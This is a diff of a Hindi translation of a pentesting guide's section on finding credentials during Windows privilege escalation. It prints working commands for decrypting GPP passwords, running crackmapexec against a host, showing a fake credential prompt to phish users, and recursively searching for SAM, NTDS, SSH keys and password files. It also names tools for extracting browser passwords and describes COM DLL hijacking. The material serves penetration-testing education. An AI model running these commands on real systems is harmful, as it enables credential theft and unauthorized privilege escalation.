+पहले एक ऐसी सुविधा उपलब्ध थी, जिससे Group Policy Preferences (GPP) के माध्यम से मशीनों के समूह पर कस्टम स्थानीय एडमिनिस्ट्रेटर खाते तैनात किए जा सकते थे। हालाँकि, इस तरीके में गंभीर सुरक्षा खामियाँ थीं। पहला, SYSVOL में XML फ़ाइलों के रूप में संग्रहीत Group Policy Objects (GPOs) को डोमेन का कोई भी उपयोगकर्ता एक्सेस कर सकता था। दूसरा, इन GPPs में मौजूद पासवर्ड, जो सार्वजनिक रूप से दस्तावेज़ीकृत डिफ़ॉल्ट कुंजी का उपयोग करके AES256 से एन्क्रिप्ट किए गए थे, किसी भी प्रमाणित उपयोगकर्ता द्वारा डिक्रिप्ट किए जा सकते थे। इससे गंभीर जोखिम पैदा हुआ, क्योंकि इससे उपयोगकर्ताओं को उन्नत विशेषाधिकार मिल सकते थे।
 
-इस जोखिम को कम करने के लिए एक ऐसा function विकसित किया गया, जो locally cached GPP फ़ाइलों को scan करके ऐसा non-empty "cpassword" field खोजता है। ऐसी फ़ाइल मिलने पर, function पासवर्ड decrypt करके एक custom PowerShell object लौटाता है। इस object में GPP और फ़ाइल की location की जानकारी शामिल होती है, जिससे इस security vulnerability की पहचान और remediation में मदद मिलती है।
+इस जोखिम को कम करने के लिए, एक फ़ंक्शन विकसित किया गया जो स्थानीय रूप से कैश की गई ऐसी GPP फ़ाइलों को खोजता है जिनमें "cpassword" फ़ील्ड खाली नहीं होता। ऐसी फ़ाइल मिलने पर, फ़ंक्शन पासवर्ड को डिक्रिप्ट करके एक कस्टम PowerShell ऑब्जेक्ट लौटाता है। इस ऑब्जेक्ट में GPP और फ़ाइल के स्थान का विवरण शामिल होता है, जिससे इस सुरक्षा भेद्यता की पहचान और उसका निवारण करने में मदद मिलती है।
 
-इन फ़ाइलों को `C:\ProgramData\Microsoft\Group Policy\history` या _**C:\Documents and Settings\All Users\Application Data\Microsoft\Group Policy\history** (W Vista से पहले)_ में खोजें:
+इन फ़ाइलों को `C:\ProgramData\Microsoft\Group Policy\history` में या _**C:\Documents और Settings\All Users\Application Data\Microsoft\Group Policy\history** (W Vista से पहले)_ में खोजें:
 
 - Groups.xml
 - Services.xml
@@ -1782,7 +1785,7 @@ AppData\Roaming\gcloud\access_tokens.db
 - Printers.xml
 - Drives.xml
 
-**cPassword decrypt करने के लिए:**
+**cPassword डिक्रिप्ट करने के लिए:**
 
 ```bash
 #To decrypt these passwords you can decrypt it using
@@ -1795,7 +1798,7 @@ gpp-decrypt j1Uyj3Vx8TY9LtLZil2uAuZkFQA/4latT76ZwgdHdhw
 crackmapexec smb 10.10.10.10 -u username -p pwd -M gpp_autologin
 ```
 
-### IIS Web Config
+### <span class="translation-source-anchor" id="iis-web-config"></span>IIS वेब कॉन्फ़िगरेशन
 
 ```bash
 Get-Childitem –Path C:\inetpub\ -Include web.config -File -Recurse -ErrorAction SilentlyContinue
@@ -1812,7 +1815,7 @@ Get-Childitem –Path C:\inetpub\ -Include web.config -File -Recurse -ErrorActio
 Get-Childitem –Path C:\xampp\ -Include web.config -File -Recurse -ErrorAction SilentlyContinue
 ```
 
-credentials के साथ web.config का उदाहरण:
+क्रेडेंशियल वाले web.config का उदाहरण:
 
 ```xml
 <authentication mode="Forms">
@@ -1824,18 +1827,18 @@ credentials के साथ web.config का उदाहरण:
 </authentication>
 ```
 
-### IIS webroot में backup archives
+### <span class="translation-source-anchor" id="backup-archives-in-an-iis-webroot"></span>IIS वेब रूट में बैकअप संग्रह
 
-Served webroot में सीधे रखा गया पुराना ZIP backup, पिछली configuration files और दोबारा इस्तेमाल किए जा सकने वाले credentials उजागर कर सकता है। इसे exposure मानने से पहले, साइट का configured physical path और यह जांचें कि archive वास्तव में HTTP के ज़रिए उपलब्ध है या नहीं। डिफ़ॉल्ट C:\inetpub\wwwroot path केवल एक संभावित स्थान है। एक त्वरित local inventory, archives खोले बिना, नाम और आकार सूचीबद्ध कर सकती है:
+सेव किए जा रहे वेब रूट में सीधे रखी गई पुरानी ZIP बैकअप फ़ाइल से पिछली कॉन्फ़िगरेशन फ़ाइलें और फिर से इस्तेमाल किए जा सकने वाले क्रेडेंशियल उजागर हो सकते हैं। इसे उजागर जानकारी मानने से पहले साइट का कॉन्फ़िगर किया गया भौतिक पथ जाँचें और पता करें कि संग्रह वास्तव में HTTP के माध्यम से पहुँच योग्य है या नहीं। डिफ़ॉल्ट `C:\inetpub\wwwroot` पथ केवल एक संभावित स्थान है। स्थानीय फ़ाइलों की त्वरित सूची से संग्रह खोले बिना उनके नाम और आकार देखे जा सकते हैं:
 
 ```powershell
 Get-ChildItem -LiteralPath 'C:\inetpub\wwwroot' -File -Filter '*.zip' -ErrorAction SilentlyContinue |
   Where-Object Name -Match 'backup' | Select-Object Name, Length
 ```
 
-किसी archive का नाम यह साबित नहीं करता कि उसमें कोई secret है या उससे प्राप्त credential अधिक privilege देता है।
+संग्रह के नाम से यह साबित नहीं होता कि उसमें कोई गुप्त जानकारी है या उससे मिला क्रेडेंशियल उच्चतर विशेषाधिकार देता है।
 
-### OpenVPN credentials
+### <span class="translation-source-anchor" id="openvpn-credentials"></span>OpenVPN क्रेडेंशियल
 
 ```csharp
 Add-Type -AssemblyName System.Security
@@ -1857,7 +1860,7 @@ foreach ($item in $items)
 }
 ```
 
-### लॉग्स
+### <span class="translation-source-anchor" id="logs"></span>लॉग
 
 ```bash
 # IIS
@@ -1867,9 +1870,9 @@ C:\inetpub\logs\LogFiles\*
 Get-Childitem –Path C:\ -Include access.log,error.log -File -Recurse -ErrorAction SilentlyContinue
 ```
 
-### क्रेडेंशियल्स माँगें
+### <span class="translation-source-anchor" id="ask-for-credentials"></span>क्रेडेंशियल माँगें
 
-अगर आपको लगता है कि उपयोगकर्ता को अपने क्रेडेंशियल्स या किसी दूसरे उपयोगकर्ता के क्रेडेंशियल्स पता हो सकते हैं, तो आप उससे **क्रेडेंशियल्स दर्ज करने के लिए कह सकते हैं** (ध्यान दें कि क्लाइंट से सीधे **क्रेडेंशियल्स** माँगना वास्तव में **जोखिम भरा** है):
+यदि आपको लगता है कि उपयोगकर्ता उन्हें जानता हो सकता है, तो आप हमेशा **उपयोगकर्ता से उसके क्रेडेंशियल या किसी अन्य उपयोगकर्ता के क्रेडेंशियल दर्ज करने के लिए कह सकते हैं** (ध्यान दें कि क्लाइंट से सीधे **क्रेडेंशियल** **माँगना** वास्तव में **जोखिम भरा** है):
 
 ```bash
 $cred = $host.ui.promptforcredential('Failed Authentication','',[Environment]::UserDomainName+'\'+[Environment]::UserName,[Environment]::UserDomainName); $cred.getnetworkcredential().password
@@ -1879,9 +1882,9 @@ $cred = $host.ui.promptforcredential('Failed Authentication','',[Environment]::U
 $cred.GetNetworkCredential() | fl
 ```
 
-### **क्रेडेंशियल्स वाली संभावित फ़ाइलों के नाम**
+### <span class="translation-source-anchor" id="possible-filenames-containing-credentials"></span>**क्रेडेंशियल वाले संभावित फ़ाइल नाम**
 
-ऐसी ज्ञात फ़ाइलें जिनमें कुछ समय पहले **पासवर्ड** **clear-text** या **Base64** में मौजूद थे
+ज्ञात फ़ाइलें जिनमें कुछ समय पहले **पासवर्ड** **सादे-पाठ** या **Base64** में होते थे
 
 ```bash
 $env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history
@@ -1948,7 +1951,7 @@ TypedURLs       #IE
 %USERPROFILE%\LocalS~1\Tempor~1\Content.IE5\index.dat
 ```
 
-#### Password Safe एक्सटेंशन के बिना फ़ाइलनाम-सूची वाला संस्करण
+#### <span class="translation-source-anchor" id="filename-list-variant-without-the-password-safe-extension"></span>Password Safe एक्सटेंशन के बिना फ़ाइल-नाम सूची का रूपांतर
 
 ```bash
 $env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history
@@ -2014,18 +2017,18 @@ TypedURLs       #IE
 %USERPROFILE%\LocalS~1\Tempor~1\Content.IE5\index.dat
 ```
 
-Password Safe v3 databases आम तौर पर `.psafe3` extension का उपयोग करते हैं। मेल खाने वाले filename को encrypted vault का संभावित संकेत मानें; उसकी मौजूदगी से यह साबित नहीं होता कि आप उसे पढ़ सकते हैं, unlock कर सकते हैं या उसमें संग्रहीत credentials का उपयोग कर सकते हैं। ऐसी files कहाँ संग्रहीत हैं, इसकी समीक्षा करते समय सुलभ user profiles और configured file-sharing roots जाँचें।
+Password Safe v3 डेटाबेस में आम तौर पर `.psafe3` एक्सटेंशन होता है। मिलते-जुलते फ़ाइल नाम को एन्क्रिप्टेड वॉल्ट का संभावित सुराग मानें; फ़ाइल मौजूद होने से यह सिद्ध नहीं होता कि आप उसे पढ़ सकते हैं, अनलॉक कर सकते हैं या उसमें संग्रहीत क्रेडेंशियल इस्तेमाल कर सकते हैं। ऐसी फ़ाइलें कहाँ संग्रहीत हैं, इसकी समीक्षा करते समय उन उपयोगकर्ता प्रोफ़ाइलों और कॉन्फ़िगर किए गए फ़ाइल-साझाकरण रूटों की जाँच करें जिन तक पहुँच उपलब्ध है।
 
-पढ़ने योग्य KeePass `.kdbx` भी केवल encrypted vault का संभावित संकेत है। उसे unlock करने के लिए वास्तविक master-password और कोई भी configured key-file या account factors आवश्यक हैं। यदि किसी authorized review में किसी entry में LM:NT hash pair मिलता है, तो [pass-the-hash](../ntlm/README.md#pass-the-hash) पर विचार करने से पहले बताए गए account की पुष्टि करें और जाँचें कि NT hash मौजूदा है तथा target की NTLM service उसे स्वीकार करती है या नहीं। Vault entry अपने आप Administrator या SYSTEM अधिकार नहीं देती; remote service access, account rights और service-execution का कोई अलग चरण भी आवश्यक हैं। Inventory में vault का path और readability दर्ज होनी चाहिए, database या संग्रहीत credentials प्रिंट नहीं करने चाहिए।
+पठनीय KeePass `.kdbx` भी केवल एन्क्रिप्टेड वॉल्ट का एक सुराग है। इसे अनलॉक करने के लिए वास्तविक मास्टर पासवर्ड और कॉन्फ़िगर की गई कोई भी की-फ़ाइल या खाता-आधारित सत्यापन जानकारी आवश्यक है। यदि अधिकृत समीक्षा में किसी प्रविष्टि में LM:NT हैश की जोड़ी मिलती है, तो [हैश-पास-द-हैश](../ntlm/README.md#pass-the-hash) पर विचार करने से पहले बताए गए खाते की पुष्टि करें और जाँचें कि NT हैश अद्यतित है और लक्ष्य की NTLM सेवा उसे स्वीकार करती है या नहीं। वॉल्ट की किसी प्रविष्टि से अपने आप Administrator या SYSTEM अधिकार नहीं मिलते; रिमोट सेवा तक पहुँच, खाते के अधिकार और सेवा चलाने का कोई अलग चरण भी उपलब्ध होना चाहिए। इन्वेंटरी में वॉल्ट का पथ और उसकी पठनीयता दर्ज होनी चाहिए, डेटाबेस या संग्रहीत क्रेडेंशियल मुद्रित नहीं करने चाहिए।
 
-प्रस्तावित सभी files खोजें:
+प्रस्तावित सभी फ़ाइलों में खोजें:
 
 ```
 cd C:\
 dir /s/b /A:-D RDCMan.settings == *.rdg == *_history* == httpd.conf == .htpasswd == .gitconfig == .git-credentials == Dockerfile == docker-compose.yml == access_tokens.db == accessTokens.json == azureProfile.json == appcmd.exe == scclient.exe == *.gpg$ == *.pgp$ == *config*.php == elasticsearch.y*ml == kibana.y*ml == *.p12$ == *.cer$ == known_hosts == *id_rsa* == *id_dsa* == *.ovpn == tomcat-users.xml == web.config == *.kdbx == *.psafe3 == KeePass.config == Ntds.dit == SAM == SYSTEM == security == software == FreeSSHDservice.ini == sysprep.inf == sysprep.xml == *vnc*.ini == *vnc*.c*nf* == *vnc*.txt == *vnc*.xml == php.ini == https.conf == https-xampp.conf == my.ini == my.cnf == access.log == error.log == server.xml == ConsoleHost_history.txt == pagefile.sys == NetSetup.log == iis6.log == AppEvent.Evt == SecEvent.Evt == default.sav == security.sav == software.sav == system.sav == ntuser.dat == index.dat == bash.exe == wsl.exe 2>nul | findstr /v ".dll"
 ```
 
-#### Password Safe extension के बिना Search-command variant
+#### <span class="translation-source-anchor" id="search-command-variant-without-the-password-safe-extension"></span>Password Safe एक्सटेंशन के बिना खोज-कमांड का रूपांतर
 
 ```
 cd C:\
@@ -2036,21 +2039,21 @@ dir /s/b /A:-D RDCMan.settings == *.rdg == *_history* == httpd.conf == .htpasswd
 Get-Childitem –Path C:\ -Include *unattend*,*sysprep* -File -Recurse -ErrorAction SilentlyContinue | where {($_.Name -like "*.xml" -or $_.Name -like "*.txt" -or $_.Name -like "*.ini")}
 ```
 
-### RecycleBin में Credentials
+### <span class="translation-source-anchor" id="credentials-in-the-recyclebin"></span>RecycleBin में क्रेडेंशियल
 
-आपको Bin भी देखना चाहिए कि उसमें Credentials तो नहीं हैं
+उसमें क्रेडेंशियल खोजने के लिए आपको Bin भी जाँचना चाहिए
 
-हटाए गए backups और configuration archives के साथ-साथ ऐसी files के लिए भी सुलभ Recycle Bin entries जाँचें जिनके नाम में साफ़ तौर पर credentials का उल्लेख हो। कोई उपयोगी `.7z`, `.zip`, या `.rar` backup कई महीने पुराना हो सकता है और उसका filename साधारण हो सकता है। Windows मूल path और deletion time को `$I` record में तथा हटाई गई file को उससे जुड़े `$R` entry में रखता है; archive खोलने से पहले metadata और मौजूदा identity की read access जाँचें। क्या दिखाई देगा, यह volume, user SID और file permissions पर निर्भर करता है, इसलिए खाली listing से यह साबित नहीं होता कि कोई recoverable backup मौजूद नहीं है। Archive के नाम को जाँच के उम्मीदवार के रूप में लें, इस बात के प्रमाण के रूप में नहीं कि उसमें कोई मान्य secret है।
+डिलीट किए गए बैकअप और कॉन्फ़िगरेशन आर्काइव के साथ-साथ उन फ़ाइलों के लिए भी Recycle Bin की उन प्रविष्टियों की जाँच करें जिनके नाम में स्पष्ट रूप से क्रेडेंशियल का उल्लेख हो। काम का `.7z`, `.zip` या `.rar` बैकअप कई महीने पुराना हो सकता है और उसका फ़ाइल नाम सामान्य-सा हो सकता है। Windows मूल पथ और हटाए जाने का समय `$I` रिकॉर्ड में तथा हटाई गई फ़ाइल को उसकी जोड़ी वाली `$R` प्रविष्टि में संग्रहीत करता है; आर्काइव खोलने से पहले मेटाडेटा और वर्तमान पहचान की पढ़ने की पहुँच जाँचें। दृश्यता वॉल्यूम, उपयोगकर्ता SID और फ़ाइल अनुमतियों पर निर्भर करती है, इसलिए खाली सूची का अर्थ यह साबित नहीं होता कि पुनर्प्राप्त किया जा सकने वाला कोई बैकअप मौजूद नहीं है। आर्काइव के नाम को समीक्षा के संभावित उम्मीदवार के रूप में देखें, इस बात के प्रमाण के रूप में नहीं कि उसमें कोई मान्य गोपनीय जानकारी है।
 
-सुलभ हटाई गई `.pfx` file, **code-signing** के लिए भी एक संकेत हो सकती है। यदि उसमें सुलभ private key है, तो उस key से बदली हुई PowerShell script पर हस्ताक्षर किए जा सकते हैं; [PowerShell को private key वाला code-signing certificate चाहिए](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/set-authenticodesignature), और [AppLocker publisher rules, signer की identity और rule के दायरे का मूल्यांकन करते हैं](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/understanding-the-publisher-rule-condition-in-applocker)। दूसरे account के तहत execution के लिए मौजूदा identity को उस विशेष script में बदलाव करने में सक्षम होना चाहिए, लागू rule को उस script और target account के लिए परिणामी signature स्वीकार करना चाहिए, और कोई scheduled task या अन्य higher-privilege consumer वास्तव में उसे चलाना चाहिए। केवल `.pfx` filename, certificate subject या writable script से यह पूरी कड़ी साबित नहीं होती। Private-key सामग्री खोलने या task चलाने से पहले metadata, ACLs, policy और scheduled command की समीक्षा करें।
+पहुँच योग्य हटाई गई `.pfx` फ़ाइल **कोड-साइनिंग** का सुराग भी हो सकती है। यदि इसमें कोई सुलभ निजी कुंजी है, तो उस कुंजी से बदली हुई PowerShell स्क्रिप्ट पर हस्ताक्षर किए जा सकते हैं; [PowerShell को निजी कुंजी वाले कोड-साइनिंग प्रमाणपत्र की आवश्यकता होती है](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/set-authenticodesignature), और [AppLocker प्रकाशक नियम हस्ताक्षरकर्ता की पहचान और नियम का दायरा जाँचते हैं](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/understanding-the-publisher-rule-condition-in-applocker)। खातों के बीच निष्पादन के लिए आवश्यक है कि वर्तमान पहचान ठीक उसी स्क्रिप्ट में बदलाव कर सके, कोई प्रभावी नियम स्क्रिप्ट और लक्ष्य खाते के लिए परिणामी हस्ताक्षर स्वीकार करे, और कोई शेड्यूल किया गया कार्य या अन्य उच्च-विशेषाधिकार वाला उपभोक्ता वास्तव में उसे चलाए। केवल `.pfx` फ़ाइलनाम, प्रमाणपत्र का विषय, या लिखने योग्य स्क्रिप्ट इस शृंखला को प्रमाणित नहीं करते। निजी-कुंजी सामग्री खोलने या कार्य शुरू करने से पहले मेटाडेटा, ACL, नीति और शेड्यूल किए गए कमांड की समीक्षा करें।
 
-सुलभ messaging-client profile databases, notes और प्राप्त files में भी credentials से जुड़े संकेत देखें। BitLocker recovery export HTML या TXT के रूप में, कभी-कभी किसी नामित backup archive के अंदर, रखा हो सकता है। ऐसी सामग्री किसी अलग encrypted data volume तक पहुँच दे सकती है, जिसमें पुराने backups हों; volume और archive की जाँच केवल तभी करें जब इसकी अनुमति हो। यदि किसी backup में `NTDS.dit` शामिल है, तो offline domain credential recovery के लिए उससे मेल खाता `SYSTEM` hive भी आवश्यक है, जैसा कि [backup and privileged-groups workflow](../active-directory-methodology/privileged-groups-and-token-privileges.md) में बताया गया है। केवल filenames और locked volume से यह साबित नहीं होता कि कोई उपयोगी recovery key या domain backup मौजूद है।
+क्रेडेंशियल से जुड़े सुरागों के लिए सुलभ मैसेजिंग-क्लाइंट प्रोफ़ाइल डेटाबेस, नोट्स और प्राप्त फ़ाइलों की भी समीक्षा करें। BitLocker रिकवरी निर्यात HTML या TXT के रूप में, कभी-कभी नामित बैकअप आर्काइव के भीतर, संग्रहीत हो सकता है। ऐसी सामग्री किसी अलग एन्क्रिप्टेड डेटा वॉल्यूम तक पहुँच दे सकती है, जिसमें पुराने बैकअप हों; वॉल्यूम और आर्काइव का निरीक्षण केवल तभी करें जब इसकी अनुमति हो। यदि किसी बैकअप में `NTDS.dit` शामिल है, तो ऑफ़लाइन डोमेन क्रेडेंशियल रिकवरी के लिए मेल खाता `SYSTEM` हाइव भी आवश्यक है, जैसा कि [बैकअप और विशेषाधिकार-प्राप्त समूहों के वर्कफ़्लो](../active-directory-methodology/privileged-groups-and-token-privileges.md) में बताया गया है। केवल फ़ाइल नाम और लॉक किया हुआ वॉल्यूम यह प्रमाणित नहीं करते कि उपयोग योग्य रिकवरी कुंजी या डोमेन बैकअप मौजूद है।
 
-कई programs में सहेजे गए **passwords recover** करने के लिए आप इसका उपयोग कर सकते हैं: [http://www.nirsoft.net/password_recovery_tools.html](http://www.nirsoft.net/password_recovery_tools.html)
+कई प्रोग्रामों द्वारा सहेजे गए **पासवर्ड पुनर्प्राप्त** करने के लिए आप यह उपयोग कर सकते हैं: [http://www.nirsoft.net/password_recovery_tools.html](http://www.nirsoft.net/password_recovery_tools.html)
 
-### Registry के अंदर
+### <span class="translation-source-anchor" id="inside-the-registry"></span>रजिस्ट्री के भीतर
 
-**Credentials वाली अन्य संभावित registry keys**
+**क्रेडेंशियल वाली अन्य संभावित रजिस्ट्री कुंजियाँ**
 
 ```bash
 reg query "HKCU\Software\ORL\WinVNC3\Password"
@@ -2059,47 +2062,47 @@ reg query "HKCU\Software\TightVNC\Server"
 reg query "HKCU\Software\OpenSSH\Agent\Key"
 ```
 
-[**registry से openssh keys निकालें।**](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)
+[**रजिस्ट्री से OpenSSH कुंजियाँ निकालें।**](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)
 
-### ब्राउज़र इतिहास
+### <span class="translation-source-anchor" id="browsers-history"></span>ब्राउज़र का इतिहास
 
-आपको उन dbs की जाँच करनी चाहिए जहाँ **Chrome या Firefox** के passwords संग्रहीत होते हैं।\
-आपको उन dbs की जाँच करनी चाहिए जहाँ **Chrome, Edge, या Firefox** के passwords संग्रहीत होते हैं।\
-ब्राउज़र के इतिहास, bookmarks और favourites भी जाँचें; हो सकता है कि वहाँ कुछ **passwords संग्रहीत हों**।
+आपको उन डेटाबेस की जाँच करनी चाहिए जहाँ **Chrome या Firefox** के पासवर्ड संग्रहीत होते हैं।\
+आपको उन डेटाबेस की जाँच करनी चाहिए जहाँ **Chrome, Edge या Firefox** के पासवर्ड संग्रहीत होते हैं।\
+ब्राउज़र का इतिहास, बुकमार्क और पसंदीदा भी देखें; हो सकता है कि वहाँ कुछ **पासवर्ड संग्रहीत हों**।
 
-मौजूदा उपयोगकर्ता की सामान्य Edge **Default** profile के लिए, `Login Data` `%LOCALAPPDATA%\Microsoft\Edge\User Data\Default` में होता है, जबकि `Local State` उसकी parent `User Data` directory में होता है। [Microsoft, default profile location का दस्तावेज़ देता है](https://learn.microsoft.com/en-us/deployedge/edge-learnmore-create-user-directory-vars); कोई दूसरी profile या `UserDataDir` policy इसे कहीं और रख सकती है। फ़ाइल का मौजूद होना केवल credential store का सुराग है: पुष्टि करें कि फ़ाइलें पढ़ी जा सकती हैं, लागू उपयोगकर्ता का DPAPI context या अन्य अधिकृत key material उपलब्ध है, और saved login किसी अधिक privileged account का है या नहीं। केवल paths की enumeration के लिए database खोलने या decrypted passwords दिखाने की आवश्यकता नहीं है।
+वर्तमान उपयोगकर्ता की Edge की सामान्य **Default** प्रोफ़ाइल के लिए, `Login Data` यहाँ है: `%LOCALAPPDATA%\Microsoft\Edge\User Data\Default`, जबकि `Local State` इसकी पैरेंट `User Data` डायरेक्टरी में है। [Microsoft डिफ़ॉल्ट प्रोफ़ाइल का स्थान बताता है](https://learn.microsoft.com/en-us/deployedge/edge-learnmore-create-user-directory-vars); कोई दूसरी प्रोफ़ाइल या `UserDataDir` नीति इसका स्थान बदल सकती है। फ़ाइल का मौजूद होना केवल क्रेडेंशियल-स्टोर का एक सुराग है: पुष्टि करें कि फ़ाइलें पढ़ी जा सकती हैं, लागू उपयोगकर्ता का DPAPI संदर्भ या अन्य अधिकृत कुंजी सामग्री उपलब्ध है, और यह कि सहेजा गया लॉगिन किसी अधिक विशेषाधिकार वाले खाते का है या नहीं। केवल पथों की गणना करने के लिए डेटाबेस खोलना या डिक्रिप्ट किए गए पासवर्ड दिखाना आवश्यक नहीं है।
 
-Firefox के लिए, [Mozilla दस्तावेज़ देता है](https://support.mozilla.org/en-US/kb/recovering-important-data-from-an-old-profile) कि profile की `key4.db` और `logins.json` फ़ाइलें, key और encrypted-login की जोड़ी हैं। उनका मौजूद होना केवल एक सुराग है: जाँचें कि क्या दोनों फ़ाइलें पढ़ी जा सकती हैं, क्या उनमें saved entries हैं, और क्या key को Primary Password से सुरक्षित किया गया है—तभी निष्कर्ष निकालें कि credentials उपयोग किए जा सकते हैं। अगर मिला हुआ credential किसी domain account का है, तो उस account के प्रभावी group-control rights और उस समूह के [LAPS password पढ़ने या decrypt करने के rights](../active-directory-methodology/laps.md) की अलग-अलग समीक्षा करें; केवल browser artifacts से administrator path साबित नहीं होता।
+Firefox के लिए, [Mozilla के दस्तावेज़ों](https://support.mozilla.org/en-US/kb/recovering-important-data-from-an-old-profile) के अनुसार, प्रोफ़ाइल की `key4.db` और `logins.json` क्रमशः कुंजी और एन्क्रिप्टेड लॉगिन वाली युग्मित फ़ाइलें हैं। इनका मौजूद होना केवल एक सुराग है: यह निष्कर्ष निकालने से पहले जाँचें कि दोनों फ़ाइलें पढ़ी जा सकती हैं या नहीं, उनमें सहेजी गई प्रविष्टियाँ हैं या नहीं, और क्या Primary Password कुंजी को सुरक्षित रखता है। यदि कोई पुनर्प्राप्त क्रेडेंशियल डोमेन खाते का है, तो उस खाते के प्रभावी समूह-नियंत्रण अधिकारों और समूह के [LAPS पासवर्ड पढ़ने या डिक्रिप्ट करने के अधिकारों](../active-directory-methodology/laps.md) की अलग-अलग समीक्षा करें; केवल ब्राउज़र आर्टिफ़ैक्ट किसी व्यवस्थापक तक पहुँच का मार्ग प्रमाणित नहीं करते।
 
-ब्राउज़र से passwords निकालने के Tools:
+ब्राउज़र से पासवर्ड निकालने के टूल:
 
 - Mimikatz: `dpapi::chrome`
 - [**SharpWeb**](https://github.com/djhohnstein/SharpWeb)
 - [**SharpChromium**](https://github.com/djhohnstein/SharpChromium)
 - [**SharpDPAPI**](https://github.com/GhostPack/SharpDPAPI)
 
-### **COM DLL को Overwrite करना**
+### <span class="translation-source-anchor" id="com-dll-overwriting"></span>**COM DLL को अधिलेखित करना**
 
-**Component Object Model (COM)** Windows operating system में निर्मित एक technology है, जो अलग-अलग languages के software components के बीच **आपसी संचार** की अनुमति देती है। हर COM component की पहचान **class ID (CLSID)** से होती है और प्रत्येक component एक या अधिक interfaces के ज़रिए functionality उपलब्ध कराता है, जिनकी पहचान interface IDs (IIDs) से होती है।
+**कंपोनेंट ऑब्जेक्ट मॉडल (COM)** Windows ऑपरेटिंग सिस्टम में निर्मित एक तकनीक है, जो विभिन्न भाषाओं के सॉफ़्टवेयर घटकों के बीच **आपसी संचार** की अनुमति देती है। प्रत्येक COM घटक की **पहचान क्लास ID (CLSID) के ज़रिए की जाती है** और प्रत्येक घटक एक या अधिक इंटरफ़ेस के ज़रिए कार्यक्षमता प्रदान करता है, जिनकी पहचान इंटरफ़ेस ID (IID) से की जाती है।
 
-COM classes और interfaces क्रमशः registry में **HKEY\CLASSES\ROOT\CLSID** और **HKEY\CLASSES\ROOT\Interface** के अंतर्गत परिभाषित होते हैं। यह registry **HKEY\LOCAL\MACHINE\Software\Classes** + **HKEY\CURRENT\USER\Software\Classes** = **HKEY\CLASSES\ROOT** को merge करके बनाई जाती है।
+COM क्लास और इंटरफ़ेस रजिस्ट्री में क्रमशः **HKEY\CLASSES\ROOT\CLSID** और **HKEY\CLASSES\ROOT\Interface** के अंतर्गत परिभाषित होते हैं। यह रजिस्ट्री **HKEY\LOCAL\MACHINE\Software\Classes** + **HKEY\CURRENT\USER\Software\Classes** = **HKEY\CLASSES\ROOT.** को मर्ज करके बनाई जाती है।
 
-इस registry के CLSIDs के अंदर आपको child registry **InProcServer32** मिल सकती है, जिसमें **default value** एक **DLL** की ओर इंगित करती है और एक **ThreadingModel** नाम की value होती है, जो **Apartment** (Single-Threaded), **Free** (Multi-Threaded), **Both** (Single या Multi) या **Neutral** (Thread Neutral) हो सकती है।
+इस रजिस्ट्री के CLSID के अंदर आपको चाइल्ड रजिस्ट्री **InProcServer32** मिल सकती है, जिसमें **डिफ़ॉल्ट मान** होता है जो किसी **DLL** की ओर इंगित करता है, और **ThreadingModel** नाम का मान होता है, जो **Apartment** (सिंगल-थ्रेडेड), **Free** (मल्टी-थ्रेडेड), **Both** (सिंगल या मल्टी) या **Neutral** (थ्रेड न्यूट्रल) हो सकता है।
 
-![ब्राउज़र इतिहास - COM DLL को Overwrite करना: इस registry के CLSIDs के अंदर आपको child registry InProcServer32 मिल सकती है, जिसमें default value एक DLL की ओर इंगित करती है और एक value...](<../../images/image (729).png>)
+![ब्राउज़र इतिहास - COM DLL को अधिलेखित करना: इस रजिस्ट्री के CLSID के अंदर आपको चाइल्ड रजिस्ट्री InProcServer32 मिल सकती है, जिसमें DLL की ओर इंगित करने वाला डिफ़ॉल्ट मान और एक मान...](<../../images/image (729).png>)
 
-मूल रूप से, अगर आप निष्पादित होने वाली किसी भी **DLL को overwrite** कर सकते हैं, तो आप **privileges बढ़ा** सकते हैं—यदि वह DLL किसी दूसरे उपयोगकर्ता द्वारा निष्पादित की जाती है।
+मूल रूप से, यदि आप निष्पादित होने वाली किसी भी **DLL को अधिलेखित** कर सकते हैं, तो आप **विशेषाधिकार बढ़ा** सकते हैं, यदि उस DLL को किसी अन्य उपयोगकर्ता द्वारा निष्पादित किया जाना हो।
 
-हमलावर persistence mechanism के रूप में COM Hijacking का उपयोग कैसे करते हैं, यह जानने के लिए देखें:
+यह जानने के लिए कि हमलावर COM हाइजैकिंग का उपयोग स्थायित्व तंत्र के रूप में कैसे करते हैं, देखें:
 
 
 {{#ref}}
 com-hijacking.md
 {{#endref}}
 
-### **Files और registry में सामान्य Password खोज**
+### <span class="translation-source-anchor" id="generic-password-search-in-files-and-registry"></span>**फ़ाइलों और रजिस्ट्री में सामान्य पासवर्ड खोजें**
 
-**फ़ाइल के contents खोजें**
+**फ़ाइल की सामग्री खोजें**
 
 ```bash
 cd C:\ & findstr /SI /M "password" *.xml *.ini *.txt
@@ -2115,7 +2118,7 @@ where /R C:\ user.txt
 where /R C:\ *.ini
 ```
 
-**key names और passwords के लिए Registry में खोजें**
+**कुंजी नाम और पासवर्ड के लिए रजिस्ट्री खोजें**
 
 ```bash
 REG QUERY HKLM /F "password" /t REG_SZ /S /K
@@ -2124,13 +2127,13 @@ REG QUERY HKLM /F "password" /t REG_SZ /S /d
 REG QUERY HKCU /F "password" /t REG_SZ /S /d
 ```
 
-### पासवर्ड खोजने वाले टूल
+### <span class="translation-source-anchor" id="tools-that-search-for-passwords"></span>पासवर्ड खोजने वाले टूल
 
-[**MSF-Credentials Plugin**](https://github.com/carlospolop/MSF-Credentials) **एक msf** plugin है। मैंने यह plugin victim के अंदर credentials खोजने वाले हर metasploit POST module को **स्वचालित रूप से चलाने** के लिए बनाया है।\
-[**Winpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) इस पेज पर बताए गए पासवर्ड वाली सभी फ़ाइलों को स्वचालित रूप से खोजता है।\
-[**Lazagne**](https://github.com/AlessandroZ/LaZagne) किसी system से पासवर्ड निकालने के लिए एक और बेहतरीन टूल है।
